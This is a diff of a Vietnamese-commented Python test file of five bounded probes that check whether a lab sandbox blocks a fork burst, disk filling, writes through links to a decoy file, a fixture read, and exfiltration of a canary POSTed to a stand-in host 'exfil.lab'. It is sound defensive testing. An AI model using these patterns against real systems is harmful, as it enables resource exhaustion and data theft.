@@ -1,17 +1,37 @@
 """Năm probe tấn công chính sandbox của bạn (phần 4). Chạy BÊN TRONG sandbox.
 
-Mỗi probe trả về "blocked" (control đã chặn) hoặc "LEAKED" (lọt). Mọi kết quả khác coi như lọt.
+Mỗi probe trả về "blocked" (control đã chặn), "LEAKED" (lọt) hoặc chẩn đoán lỗi phép đo.
 Probe được thiết kế có giới hạn: không làm treo máy nếu lỡ chạy ngoài sandbox.
 """
 import errno
 import os
+from pathlib import Path
 import subprocess
+import sys
 import urllib.request
 
 # File mồi do lab/setup.sh tạo sẵn, nằm NGOÀI workspace. Không bao giờ trỏ vào file hệ thống thật.
 OUTSIDE = os.environ.get("D24_OUTSIDE", os.path.expanduser("~/d24_outside.txt"))
 WORKSPACE = os.environ.get("D24_WORKSPACE", os.path.abspath("workspace"))
 EXFIL_URL = os.environ.get("D24_EXFIL_URL", "http://exfil.lab:8099/collect")
+READ_FIXTURE = Path(__file__).resolve().with_name("read-fixture.txt")
+
+
+def denied_read_probe() -> str:
+    """Attempt a bounded read of a known, non-secret fixture."""
+    marker = b"D24-PUBLIC-FIXTURE"
+    try:
+        with READ_FIXTURE.open("rb") as fixture:
+            actual = fixture.read(len(marker))
+    except OSError as error:
+        if error.errno not in (errno.EACCES, errno.EPERM):
+            raise
+        print(f"denied_read: {errno.errorcode[error.errno]}: {error.strerror}", file=sys.stderr)
+        return "blocked"
+
+    if actual != marker:
+        raise ValueError("denied_read: unexpected fixture content")
+    return "LEAKED"
 
 
 def fork_probe(n: int = 500) -> str:
@@ -21,7 +41,10 @@ def fork_probe(n: int = 500) -> str:
         for _ in range(n):
             procs.append(subprocess.Popen(["sleep", "5"]))
         return "LEAKED"                                  # tạo đủ n process → không có giới hạn
-    except OSError:                                      # EAGAIN: Resource temporarily unavailable
+    except OSError as error:
+        if error.errno != errno.EAGAIN:
+            return f"error: tạo tiến trình: {error}"
+        print(f"fork_bomb: EAGAIN: {error.strerror}", file=sys.stderr)
         return "blocked"
     finally:
         for p in procs:
@@ -66,6 +89,7 @@ def disk_probe(mb: int = 256, path: str | None = None) -> str:
         return "LEAKED"
     except OSError as e:
         if e.errno in (errno.ENOSPC, errno.EDQUOT, errno.EFBIG):   # hết chỗ, hết quota, vượt ulimit -f
+            print(f"disk_fill: {errno.errorcode[e.errno]}: {e.strerror}", file=sys.stderr)
             return "blocked"
         return f"error: {e}"
     finally:
@@ -74,15 +98,22 @@ def disk_probe(mb: int = 256, path: str | None = None) -> str:
 
 
 def _write_through(make_link, link: str) -> str:
+    created = False
+    stage = "tạo link"
     try:
         make_link(OUTSIDE, link)
+        created = True
+        stage = "ghi file mồi"
         with open(link, "a") as f:
             f.write("x")                                 # ghi xuyên link → chạm file ngoài workspace
         return "LEAKED"
-    except OSError:
-        return "blocked"
+    except OSError as error:
+        if error.errno in (errno.EACCES, errno.EPERM, errno.EROFS):
+            print(f"{stage}: {errno.errorcode[error.errno]}: {error.strerror}", file=sys.stderr)
+            return "blocked"
+        return f"error: {stage}: {error}"
     finally:
-        if os.path.lexists(link):
+        if created:
             os.remove(link)
 
 
@@ -101,5 +132,10 @@ def exfil_probe(canary: str) -> str:
     try:
         urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)
         return "LEAKED"
-    except OSError:
-        return "blocked"
+    except urllib.error.HTTPError as error:
+        if error.code == 403:
+            print(f"exfiltration: HTTP 403: {error.reason}", file=sys.stderr)
+            return "blocked"
+        return f"error: {error}"
+    except OSError as error:
+        return f"error: {error}"
